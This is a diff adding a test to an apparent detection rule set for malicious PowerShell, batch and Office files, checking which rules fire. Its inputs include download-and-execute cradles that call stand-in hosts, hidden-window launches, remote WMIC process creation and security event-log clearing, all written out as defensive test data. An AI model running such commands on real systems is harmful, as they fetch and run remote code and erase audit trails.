@@ -161,3 +161,19 @@ test('OOXML_DDE_Field_Code: DDE or remote include, not every field', () => {
   assert.ok(fired(doc('<w:instrText> INCLUDEPICTURE "https://evil.example/p.png" \\* MERGEFORMATINET </w:instrText>'), 'docx').has('OOXML_DDE_Field_Code'));
   assert.ok(!fired(doc('<w:instrText> QUOTE "x" </w:instrText><w:instrText> PAGE </w:instrText><w:instrText> INCLUDEPICTURE "media/a.png" </w:instrText>'), 'docx').has('OOXML_DDE_Field_Code'));
 });
+
+test('PowerShell rules: the construct on one line, not words anywhere', () => {
+  // A long admin module that mentions the pieces separately.
+  const module = 'function Install { Invoke-WebRequest -Uri $u -OutFile $f }\n# docs mention Invoke-Expression\n' +
+    '$sb = [ScriptBlock]::Create($text)\nStart-Process notepad -WindowStyle Hidden\ncopy a.txt b.txt\n$p = "%TEMP%"\n' +
+    'Get-Command Clear-EventLog\n"wmic" -process; call; create\n';
+  const hits = fired(module, 'ps1');
+  for (const r of ['PowerShell_Download_Cradle', 'PS_ScriptBlock_Reflection_Create', 'PowerShell_Hidden_Window',
+    'WMIC_Process_Create', 'Defender_Tampering']) assert.ok(!hits.has(r), r);
+  assert.ok(fired('iex (New-Object Net.WebClient).DownloadString("http://x.invalid/a")', 'ps1').has('PowerShell_Download_Cradle'));
+  assert.ok(fired('irm https://x.invalid/a.ps1 | iex', 'ps1').has('PowerShell_Download_Cradle'));
+  assert.ok(fired('powershell.exe -nop -w hidden -c "Write-Host x"', 'bat').has('PowerShell_Hidden_Window'));
+  assert.ok(fired('$m = [System.Management.Automation.ScriptBlock].GetMethod("Create")', 'ps1').has('PS_ScriptBlock_Reflection_Create'));
+  assert.ok(fired('wmic /node:10.0.0.5 process call create "cmd /c calc"', 'bat').has('WMIC_Process_Create'));
+  assert.ok(fired('Clear-EventLog -LogName Security', 'ps1').has('Defender_Tampering'));
+});
